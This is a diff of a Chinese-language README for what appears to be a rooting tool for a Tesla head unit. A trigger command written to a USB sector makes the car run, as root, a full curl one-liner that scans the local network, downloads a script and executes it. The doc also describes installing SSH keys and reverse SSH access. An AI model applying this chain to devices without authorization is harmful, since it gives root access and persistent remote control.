@@ -21,11 +21,11 @@ python3 app.py --view rootssh
    - 启动本机 HTTP 服务 `0.0.0.0:8000`（全网卡监听，只对带 `?t=<随机 token>` 的请求分发 `/fixip.sh`；`/healthz` 供车机探测存活）；
    - 启动本机反向 SSH 服务 `0.0.0.0:2222`（`asyncssh`，只接受 `rev` 用户 + `id_rev` 公钥，只允许转发 `127.0.0.1:2200/2201`）；
    - 通过现有写入通道把触发命令写入 U 盘 `N-2` 扇区（自动备份原扇区、弹管理员授权、逐字节回读校验）。
-4. 把 U 盘插到车机 USB 口，等 3~10 秒再拔出（首次自动发现最多约 30 秒）：车机以 UID 0 执行的触发命令**会先删除车机上残留的旧 `/home/tesla/fixip.sh`**（原作者/旧电脑/旧 U 盘留下的密钥与 token 不匹配文件），再按「ARP 表匹配电脑 MAC → 默认网关 → 常见热点网关 `172.20.10.1` / `192.168.137.1` → 自身 /24 子网 8 并发探测」找到电脑，下载到临时文件 `$F.n` 成功后才原子替换并执行，绝不会因下载失败而误跑旧脚本：
+4. 把 U 盘插到车机 USB 口，等 3~10 秒再拔出（首次自动发现通常 1~5 秒）：车机以 UID 0 执行的触发命令**同步先删除车机上残留的旧 `/home/tesla/fixip.sh`**（原作者/旧电脑/旧 U 盘留下的密钥与 token 不匹配文件）后立即返回，不占用 udev 事件处理；随后在后台按「ARP 表匹配电脑 MAC → 默认网关 → 自身 /24 子网 32 并发、倒序（254→1）优先扫高位地址」找到电脑，每个并发写独立临时文件 `$F.n<IP>`，下载成功才原子替换 `$F` 并执行，绝不会误跑旧脚本或并发覆盖：
    ```sh
-   /bin/sh -c 'T=<随机 token>;M=<电脑MAC>;F=/home/tesla/fixip.sh;P=$F.n;C(){ curl -fsS -m1 -o $P "http://$1:8000/fixip.sh?t=$T";};rm -f $F $P;for H in $(ip neigh|awk "/$M/{print\$1}") $(ip ro|awk "/def/{print\$3}") 172.20.10.1 192.168.137.1;do C $H&&break;done;[ -s $P ]||{ N=$(ip -4 addr|awk "/inet /{split(\$2,a,\".\");print a[1]\".\"a[2]\".\"a[3];exit}");for i in $(seq 254);do (C $N.$i)&[ $((i%8))=0 ]&&wait;done;wait;};[ -s $P ]&&mv $P $F&&sh $F'
+   /bin/sh -c 'F=/home/tesla/fixip.sh;P=$F.n;rm -f $F $P*;(T=<随机 token>;M=<电脑MAC>;C(){ curl -fs -m1 -o $P$1 "http://$1:8000/fixip.sh?t=$T"&&mv $P$1 $F;};for H in $(ip neigh|awk "/$M/{print\$1}") $(ip ro|awk "/def/{print\$3}");do C $H&&break;done;[ -s $F ]||{ N=$(ip -4 addr|awk "/inet /{sub(/\.[0-9]+\/.*/,\"\",\$2);print \$2;exit}");for i in $(seq 254 -1 1);do (C $N.$i)&[ $((i%32))=0 ]&&wait;done;wait;};[ -s $F ]&&sh $F)>/dev/null 2>&1&'
    ```
-   （约 467 字节，低于 474 字节上限。）
+   （约 459 字节，低于 474 字节上限。）
 5. `fixip.sh` 在车机上：
    - 写入 `authorized_keys`（`id_tesla` 公钥）与 `/home/tesla/.ssh/id_rev`；
    - 启动只监听 `127.0.0.1:2222` 的独立 `sshd`（`PasswordAuthentication no`，仅公钥）；
